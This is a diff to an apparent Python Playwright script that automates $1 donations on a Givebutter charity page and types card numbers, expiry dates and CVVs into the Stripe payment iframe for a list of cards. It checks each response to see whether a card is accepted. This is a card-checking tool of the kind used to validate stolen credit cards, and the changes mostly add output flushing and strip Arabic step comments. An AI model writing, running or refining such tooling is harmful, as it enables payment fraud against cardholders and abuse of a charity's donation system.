@@ -1,7 +1,10 @@
 import asyncio
 import json
 import random
+import sys
 from playwright.async_api import async_playwright
+
+sys.stdout.reconfigure(line_buffering=True)
 
 
 async def check_givebutter(card_input):
@@ -43,12 +46,10 @@ async def check_givebutter(card_input):
         page.on("response", handle_response)
 
         try:
-            # 1. فتح الصفحة والانتظار حتى تحميل الـ Widget بالكامل
-            print("[*] Opening Givebutter page...")
+            print("[*] Opening Givebutter page...", flush=True)
             await page.goto("https://givebutter.com/embed/c/mfspdx", wait_until="networkidle", timeout=60000)
             await page.wait_for_timeout(6000)
 
-            # 2. البحث عن الـ iframe الخاص بالفورم
             target_frame = None
             for _ in range(30):
                 for f in page.frames:
@@ -62,32 +63,29 @@ async def check_givebutter(card_input):
             if not target_frame:
                 return {"status": "ERROR", "message": "Givebutter iframe not found"}
 
-            print("[+] Found Givebutter iframe")
+            print("[+] Found Givebutter iframe", flush=True)
 
-            # 3. تعبئة المبلغ (1$)
             try:
                 amt = target_frame.locator('input[name="amount"], input[placeholder*="amount" i], input[placeholder*="0.00" i]').first
                 if await amt.count() > 0:
                     await amt.click()
                     await amt.fill("1")
                     await page.wait_for_timeout(1000)
-                    print("[+] Amount filled")
+                    print("[+] Amount filled", flush=True)
             except Exception as e:
-                print(f"[!] Amount fill error: {e}")
+                print(f"[!] Amount fill error: {e}", flush=True)
 
-            # 4. الضغط على Continue الأولي
             for btn_text in ["Continue", "Next", "Donate"]:
                 try:
                     btn = target_frame.locator(f'button:has-text("{btn_text}")').first
                     if await btn.count() > 0 and await btn.is_visible():
                         await btn.click(timeout=5000)
                         await page.wait_for_timeout(2000)
-                        print(f"[+] Clicked {btn_text}")
+                        print(f"[+] Clicked {btn_text}", flush=True)
                         break
                 except Exception:
                     pass
 
-            # 5. تعبئة البيانات الشخصية
             for field, value in [
                 ('input[name="first_name"], input[name="firstName"]', "Wafa"),
                 ('input[name="last_name"], input[name="lastName"]', "Bro"),
@@ -105,7 +103,6 @@ async def check_givebutter(card_input):
                 except Exception:
                     pass
 
-            # تعبئة الولاية
             try:
                 state_sel = target_frame.locator('select[name="state"]').first
                 if await state_sel.count() > 0:
@@ -115,19 +112,17 @@ async def check_givebutter(card_input):
 
             await page.wait_for_timeout(1500)
 
-            # 6. الضغط على Continue الثاني
             for btn_text in ["Continue", "Next", "Pay", "Donate"]:
                 try:
                     btn = target_frame.locator(f'button:has-text("{btn_text}")').first
                     if await btn.count() > 0 and await btn.is_visible():
                         await btn.click(timeout=5000)
                         await page.wait_for_timeout(3000)
-                        print(f"[+] Clicked {btn_text} after info")
+                        print(f"[+] Clicked {btn_text} after info", flush=True)
                         break
                 except Exception:
                     pass
 
-            # 7. إدخال الكارت في Stripe iframe
             card_frame = None
             for _ in range(30):
                 for f in page.frames:
@@ -141,7 +136,7 @@ async def check_givebutter(card_input):
             if not card_frame:
                 return {"status": "ERROR", "message": "Stripe iframe not found"}
 
-            print("[+] Found Stripe iframe")
+            print("[+] Found Stripe iframe", flush=True)
 
             async def type_card(field_selectors, value):
                 for sel in field_selectors:
@@ -157,38 +152,35 @@ async def check_givebutter(card_input):
                         continue
                 return False
 
-            print("[*] Typing card details...")
+            print("[*] Typing card details...", flush=True)
             await type_card(['input[name="cardnumber"]', 'input[name="number"]', 'input[autocomplete="cc-number"]'], cc)
             await type_card(['input[name="exp-date"]', 'input[name="expiry"]', 'input[autocomplete="cc-exp"]'], f"{mm}/{yy[-2:]}")
             await type_card(['input[name="cvc"]', 'input[autocomplete="cc-csc"]'], cvv)
 
             await page.wait_for_timeout(2000)
 
-            # 8. الضغط على Donate النهائي
-            print("[*] Clicking final Donate...")
+            print("[*] Clicking final Donate...", flush=True)
             for btn_text in ["Donate", "Pay", "Submit", "Give"]:
                 try:
                     btn = target_frame.locator(f'button:has-text("{btn_text}")').last
                     if await btn.count() > 0 and await btn.is_visible():
                         await btn.click(timeout=5000)
-                        print(f"[+] Final {btn_text} clicked")
+                        print(f"[+] Final {btn_text} clicked", flush=True)
                         break
                 except Exception:
                     pass
 
-            # 9. الانتظار حتى الـ Response
-            print("[*] Waiting for response...")
+            print("[*] Waiting for response...", flush=True)
             for _ in range(60):
                 await page.wait_for_timeout(1000)
                 if response_data["body"]:
                     break
 
-            # 10. تحليل الرد
             if not response_data["body"]:
                 return {"status": "ERROR", "message": "No response from server (timeout)"}
 
-            print(f"[+] Response Status: {response_data['status']}")
-            print(f"[+] Response Body: {response_data['body'][:300]}")
+            print(f"[+] Response Status: {response_data['status']}", flush=True)
+            print(f"[+] Response Body: {response_data['body'][:300]}", flush=True)
 
             try:
                 res_json = json.loads(response_data["body"])
@@ -232,11 +224,11 @@ async def main():
     ]
 
     for card in cards:
-        print(f"\n{'=' * 60}")
-        print(f"[*] Checking: {card}")
-        print(f"{'=' * 60}")
+        print(f"\n{'=' * 60}", flush=True)
+        print(f"[*] Checking: {card}", flush=True)
+        print(f"{'=' * 60}", flush=True)
         result = await check_givebutter(card)
-        print(f"[+] Result: {result}")
+        print(f"[+] Result: {result}", flush=True)
 
 
 if __name__ == "__main__":
